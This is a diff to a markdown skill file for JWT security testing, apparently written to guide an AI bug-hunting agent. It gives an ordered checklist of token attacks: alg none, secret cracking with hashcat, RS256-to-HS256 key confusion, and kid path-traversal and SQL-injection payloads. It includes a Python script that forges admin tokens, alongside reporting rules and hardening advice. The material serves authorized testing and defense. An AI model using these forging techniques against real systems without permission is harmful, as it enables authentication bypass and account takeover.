@@ -3,81 +3,52 @@ name: jwt
 description: "JSON Web Token (JWT) security testing. Use when a target uses JWTs (alg confusion, weak secrets, claim tampering)."
 metadata:
   user-invocable: "true"
+  credit: "Start here: written for osm, with ideas from Claude-BugHunter by Sachin Sharma (CC BY 4.0), see LICENSES"
 ---
 
 # JSON Web Tokens (JWT) Security
 
-## Shortcut
+## Start here
 
-### Mis-Configurations
+Use when a cookie, header or answer holds eyJ....eyJ....: log in, then decode the first two parts (base64url).
+The aim: a token you changed that the server still believes.
 
-- Adding, removing and modifying claims
-  - when pen-testing JWT tokens, make sure user can't set the algorithm to `none`
-  - or is able to switch between `RSA` and `HMAC`
-- Changing the signature algorithm
-- Removing the signature entirely
-- Brute-forcing a weak signature key
-  - or maybe leaking the secret using XXE or SSRF
-- you can also use [JWT Tool](https://github.com/ticarpi/jwt_tool)
+Test, in this order
+1. Does the token decide? Without it, and with its last characters changed. Still logged in with the changed
+   one: the signature isn't checked, so just edit the claims.
+2. alg none: header {"alg":"none"}, also None, NONE, nOnE; the signature empty, the last dot stays.
+3. HS256: a weak secret. hashcat -m 16500 token words.txt, or john; try secret, the app's name, and what
+   its JavaScript, .env, source or errors show.
+4. RS256: sign as HS256 with the public key as the secret. The key: /jwks.json, /.well-known/jwks.json,
+   /public.pem, the site's certificate, or worked out from two tokens (rsa_sign2n). Try the PEM with and
+   without its last newline: each is another secret.
+5. kid: ../../../../dev/null and an empty secret; a file whose content you know; x' UNION SELECT 'k'-- - and
+   secret k.
+6. jwk in the header with your own public key; jku or x5u to a key list of yours (also through an open
+   redirect or upload on an allowed host). jku is fetched: ssrf too.
+7. Claims: sub, id, email, role, admin, tenant. exp long past, and after logout or a new password?
+   A token of another app or environment (aud, iss)?
 
-### Read Sensitive Information
-
-JWT token should be used for integrity not confidentiality
-
-### Header Injection
-
-Instructing the server which key to use when verifying the signature. Harden parsing and outbound fetches for:
-
-- `jwk` (inline JWK) — rarely safe to accept from untrusted senders
-- `jku`/`x5u` (remote keys) — pin domains, enforce TLS, short TTLs, and `kid` uniqueness
-- `kid` (Key ID) — guard against injection (path traversal/SQLi), collisions, and cache poisoning
-
-### Same Origin Policy
-
-SOP prevents the malicious script hosted on a.com from reading the HTML data returned from b.com
-This keeps the malicious script on A from obtaining sensitive information embedded in B.
-
-## Mechanisms
-
-JSON Web Tokens (JWT) are an open standard (RFC 7519) for securely transmitting information between parties as a JSON object. JWTs consist of three parts:
-
-- **Header**: Specifies the token type and signing algorithm
-- **Payload**: Contains the claims (statements about an entity)
-- **Signature**: Verifies the token hasn't been altered
-
-Common signing algorithms:
-
-- **HS256/HS384/HS512**: HMAC + SHA-256/384/512 (symmetric)
-- **RS256/RS384/RS512**: RSA + SHA-256/384/512 (asymmetric)
-- **ES256/ES384/ES512**: ECDSA + SHA-256/384/512 (asymmetric)
-- **PS256/PS384/PS512**: RSASSA-PSS + SHA-256/384/512 (asymmetric)
-- **EdDSA (Ed25519/Ed448)**: Edwards‑curve Digital Signature Algorithm (asymmetric)
-- **none**: Unsigned token (highly insecure)
-
-Additional pitfalls:
-
-- JWS/JWE confusion: accepting an encrypted token (JWE) where a signed token (JWS) is required, or failing open when encountering unexpected `typ`/`cty`.
-- JWKS retrieval risks: SSRF via `jku`/`x5u`, insecure TLS validation, caching poisoned keys, `kid` collisions causing wrong key selection.
-- Token binding: sender‑constrained schemes (DPoP, mTLS) incorrectly implemented allow replay from other clients.
-
-```mermaid
-sequenceDiagram
-    participant User
-    participant Client
-    participant Server
-
-    User->>Client: Login with credentials
-    Client->>Server: Authentication request
-    Server->>Server: Verify credentials
-    Server->>Client: JWT token
-    Note over Client: Store JWT (prefer http‑only secure cookies or secure storage in native apps)
-
-    User->>Client: Request protected resource
-    Client->>Server: Request with JWT in header
-    Server->>Server: Validate JWT signature
-    Server->>Server: Verify claims (exp, iss, etc.)
-    Server->>Client: Protected resource
+Sign by hand (PyJWT refuses a public key as a secret, and alg none needs care):
+```python
+import base64, hashlib, hmac, json
+b = lambda x: base64.urlsafe_b64encode(x).rstrip(b"=")
+def sign(head, claims, secret=b""):
+    m = b(json.dumps(head).encode()) + b"." + b(json.dumps(claims).encode())
+    return (m + b"." + (b(hmac.new(secret, m, hashlib.sha256).digest()) if head["alg"] == "HS256" else b"")).decode()
+print(sign({"alg": "none", "typ": "JWT"}, {"sub": "admin"}))
+print(sign({"alg": "HS256", "typ": "JWT"}, {"sub": "admin"}, open("public.pem", "rb").read()))
 ```
+Keep the header's and claims' other fields as they were, kid as well; change one thing at a time.
+
+Proof
+- An answer with what only the other user or an admin sees, for a token you signed. Keep the same request with
+  your untouched token and with a broken signature (refused) beside it. Use a second account of yours.
+
+Do not report
+- Readable claims: a JWT isn't encrypted. Unless there is a secret in them.
+- A forged token that gets a 200 with your own data: a session cookie next to it decides.
+- No exp, or still valid after logout, as more than low without a way to steal it.
 
 ## Hunt
 
@@ -373,3 +344,45 @@ python3 jwt_tool.py <token> -C -d wordlist.txt
 - Disable `none` and prevent algorithm downgrades; pin `alg` per client and per issuer.
 - Bind sessions to device when possible; rotate refresh tokens on every use and revoke the previous (refresh token rotation).
 - Prefer `SameSite=Lax/Strict` HttpOnly cookies for web to reduce token exfil; avoid localStorage for access tokens.
+
+## Background
+
+JSON Web Tokens (JWT) are an open standard (RFC 7519) for securely transmitting information between parties as a JSON object. JWTs consist of three parts:
+
+- **Header**: Specifies the token type and signing algorithm
+- **Payload**: Contains the claims (statements about an entity)
+- **Signature**: Verifies the token hasn't been altered
+
+Common signing algorithms:
+
+- **HS256/HS384/HS512**: HMAC + SHA-256/384/512 (symmetric)
+- **RS256/RS384/RS512**: RSA + SHA-256/384/512 (asymmetric)
+- **ES256/ES384/ES512**: ECDSA + SHA-256/384/512 (asymmetric)
+- **PS256/PS384/PS512**: RSASSA-PSS + SHA-256/384/512 (asymmetric)
+- **EdDSA (Ed25519/Ed448)**: Edwards‑curve Digital Signature Algorithm (asymmetric)
+- **none**: Unsigned token (highly insecure)
+
+Additional pitfalls:
+
+- JWS/JWE confusion: accepting an encrypted token (JWE) where a signed token (JWS) is required, or failing open when encountering unexpected `typ`/`cty`.
+- JWKS retrieval risks: SSRF via `jku`/`x5u`, insecure TLS validation, caching poisoned keys, `kid` collisions causing wrong key selection.
+- Token binding: sender‑constrained schemes (DPoP, mTLS) incorrectly implemented allow replay from other clients.
+
+```mermaid
+sequenceDiagram
+    participant User
+    participant Client
+    participant Server
+
+    User->>Client: Login with credentials
+    Client->>Server: Authentication request
+    Server->>Server: Verify credentials
+    Server->>Client: JWT token
+    Note over Client: Store JWT (prefer http‑only secure cookies or secure storage in native apps)
+
+    User->>Client: Request protected resource
+    Client->>Server: Request with JWT in header
+    Server->>Server: Validate JWT signature
+    Server->>Server: Verify claims (exp, iss, etc.)
+    Server->>Client: Protected resource
+```
